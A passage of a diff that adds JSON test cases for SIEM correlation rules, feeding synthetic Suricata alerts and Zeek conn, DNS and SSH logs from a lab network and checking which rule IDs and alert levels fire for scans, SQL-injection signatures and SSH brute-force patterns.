@@ -1,0 +1,4583 @@
+[
+ {
+  "name": "suricata/vce-signature-is-level-12",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 9000004,
+      "rev": 1,
+      "signature": "[VCE] SQL Injection - UNION SELECT trong URI",
+      "category": "Web Application Attack",
+      "severity": 1
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100100",
+     "level": 12,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "suricata/vce-signature-low-severity-still-vce",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 9000009,
+      "rev": 1,
+      "signature": "[VCE] Mật khẩu gửi dạng rõ qua HTTP POST",
+      "category": "Web Application Attack",
+      "severity": 3
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100100",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "suricata/et-severity-1",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 2006446,
+      "rev": 1,
+      "signature": "ET WEB_SERVER Possible SQL Injection Attempt UNION SELECT",
+      "category": "Web Application Attack",
+      "severity": 1
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100101",
+     "level": 12
+    }
+   }
+  ]
+ },
+ {
+  "name": "suricata/et-severity-2",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 2024364,
+      "rev": 1,
+      "signature": "ET SCAN Possible Nmap User-Agent Observed",
+      "category": "Web Application Attack",
+      "severity": 2
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100102",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "suricata/et-severity-3",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 2099999,
+      "rev": 1,
+      "signature": "ET INFO Observed DNS Query to .lab TLD",
+      "category": "Web Application Attack",
+      "severity": 3
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100103",
+     "level": 5
+    }
+   }
+  ]
+ },
+ {
+  "name": "suricata/vce-prefix-must-be-at-start",
+  "events": [
+   {
+    "log": {
+     "timestamp": "2026-11-30T10:00:00.123456+0000",
+     "flow_id": 1234567,
+     "in_iface": "br-mophong",
+     "event_type": "alert",
+     "src_ip": "10.66.0.200",
+     "src_port": 41234,
+     "dest_ip": "10.66.0.10",
+     "dest_port": 80,
+     "proto": "TCP",
+     "alert": {
+      "action": "allowed",
+      "gid": 1,
+      "signature_id": 2099998,
+      "rev": 1,
+      "signature": "ET POLICY mentions [VCE] in the middle",
+      "category": "Web Application Attack",
+      "severity": 2
+     }
+    },
+    "location": "/vce-logs/suricata/eve.json",
+    "expect": {
+     "rule": "100102",
+     "not_rule": [
+      "100100"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "zeek/conn-ok-is-level-3",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "SF"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect": {
+     "rule": "100201",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "zeek/conn-rej-is-failed",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect": {
+     "rule": "100207"
+    }
+   }
+  ]
+ },
+ {
+  "name": "zeek/dns-normal",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "dns",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 53000,
+     "id_resp_h": "10.66.0.20",
+     "id_resp_p": 53,
+     "proto": "udp",
+     "query": "intranet.corp.test",
+     "qtype_name": "A",
+     "rcode_name": "NOERROR"
+    },
+    "location": "/vce-logs/zeek/dns.log",
+    "expect": {
+     "rule": "100202",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "zeek/notice",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "notice",
+     "note": "Scan::Port_Scan",
+     "msg": "10.66.0.200 scanned 30 ports"
+    },
+    "location": "/vce-logs/zeek/notice.log",
+    "expect": {
+     "rule": "100206",
+     "level": 6
+    }
+   }
+  ]
+ },
+ {
+  "name": "s01/portscan-25-failed-from-one-source",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    },
+    "repeat": 24
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "S0"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect": {
+     "rule": "100210",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s01/portscan-needs-same-source",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.130",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.131",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.132",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.133",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.134",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.135",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.136",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.137",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.138",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.139",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.140",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.141",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.142",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.143",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.144",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.145",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.146",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.147",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.148",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.149",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.150",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.151",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.152",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.153",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.154",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.155",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.156",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.157",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.158",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "conn",
+     "id_orig_h": "10.66.0.159",
+     "id_orig_p": 40000,
+     "id_resp_h": "10.66.0.10",
+     "id_resp_p": 80,
+     "proto": "tcp",
+     "conn_state": "REJ"
+    },
+    "location": "/vce-logs/zeek/conn.log",
+    "expect_all": {
+     "not_rule": [
+      "100210"
+     ]
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-success-after-many-attempts",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": true,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100218",
+     "level": 13,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-many-attempts-no-success",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219",
+     "level": 8
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-single-normal-login",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.50",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": true,
+     "auth_attempts": 1,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100204",
+     "level": 3
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-attempts-10-plus",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 12,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-short-sessions-correlate-100211",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 1,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "repeat": 3,
+    "expect_all": {
+     "rule": "100204"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 1,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100211",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/invariant-success-not-shadowed-by-100211",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 1,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "repeat": 3
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": true,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100218",
+     "level": 13
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/regression-multi-attempt-sessions-correlate-100220",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "repeat": 2,
+    "expect_all": {
+     "rule": "100219"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.200",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100220",
+     "level": 10,
+     "group": "vce_alert"
+    }
+   }
+  ]
+ },
+ {
+  "name": "s02/ssh-100220-needs-same-source",
+  "events": [
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.140",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.141",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
+    "location": "/vce-logs/zeek/ssh.log",
+    "expect": {
+     "rule": "100219"
+    }
+   },
+   {
+    "log": {
+     "ts": "2026-11-30T10:00:00.000000Z",
+     "uid": "CabcdefABCDEF12345",
+     "zeek_log": "ssh",
+     "id_orig_h": "10.66.0.142",
+     "id_orig_p": 50000,
+     "id_resp_h": "10.66.0.30",
+     "id_resp_p": 22,
+     "version": 2,
+     "auth_success": false,
+     "auth_attempts": 6,
+     "client": "SSH-2.0-libssh_0.10.6",
+     "server": "SSH-2.0-OpenSSH_9.7"
+    },
